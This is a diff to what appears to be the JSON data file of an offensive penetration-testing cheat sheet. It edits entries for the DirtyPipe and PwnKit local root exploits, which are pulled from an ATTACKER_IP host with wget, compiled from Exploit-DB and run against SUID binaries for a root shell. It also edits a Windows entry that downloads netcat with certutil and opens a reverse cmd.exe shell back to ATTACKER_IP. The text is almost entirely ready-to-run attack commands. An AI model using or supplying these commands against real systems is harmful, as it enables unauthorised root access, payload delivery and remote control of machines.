@@ -14118,15 +14118,15 @@
   "alternatives": [
    {
     "cmd": "searchsploit -m 50808 && gcc 50808.c -o ~/evil/dirtypipe",
-    "explanation": "[KALI] DirtyPipe, CVE-2022-0847, kernels 5.8 up to the 5.16.11, 5.15.25 and 5.10.102 fixes. Copied from the local Exploit-DB and compiled into ~/evil. Compile on the target instead if its glibc is older"
+    "explanation": "[KALI] DirtyPipe, CVE-2022-0847, kernels 5.8 up to the 5.16.11, 5.15.25 and 5.10.102 fixes. Copied from the local Exploit-DB and compiled into ~/evil. Compile on the target instead if its glibc is older. Build it on Kali first (searchsploit -m, gcc) and drop the binary in ~/evil, then serve ~/evil"
    },
    {
     "cmd": "wget http://ATTACKER_IP/dirtypipe -O /tmp/dp && chmod +x /tmp/dp && /tmp/dp /usr/bin/sudo",
-    "explanation": "Run it with any SUID-root binary as the argument; it hijacks that binary for a root shell"
+    "explanation": "Run it with any SUID-root binary as the argument; it hijacks that binary for a root shell. Build it on Kali first (searchsploit -m, gcc) and drop the binary in ~/evil, then serve ~/evil"
    },
    {
     "cmd": "wget http://ATTACKER_IP/PwnKit -O /tmp/pwnkit && chmod +x /tmp/pwnkit && /tmp/pwnkit",
-    "explanation": "PwnKit, CVE-2021-4034: a bug in polkit's pkexec, not the kernel, so the kernel version says nothing. pkexec SUID and dated before January 2022 is the test"
+    "explanation": "PwnKit, CVE-2021-4034: a bug in polkit's pkexec, not the kernel, so the kernel version says nothing. pkexec SUID and dated before January 2022 is the test. Build it on Kali first (searchsploit -m, gcc) and drop the binary in ~/evil, then serve ~/evil"
    },
    {
     "cmd": "searchsploit -m 40839 && gcc -pthread 40839.c -o dirty -lcrypt",
@@ -23468,7 +23468,7 @@
   "description": "When PowerShell is blocked or monitored, use native Windows binaries to get a shell. LOLBAS techniques + pre-compiled binaries.",
   "commands": [
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/nc64.exe C:\\Windows\\Temp\\nc.exe && C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe",
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP/nc.exe C:\\Windows\\Temp\\nc.exe && C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe",
     "explanation": "Download a netcat build with certutil and run it. The simplest Windows callback, and the one most likely to be caught on disk"
    },
    {
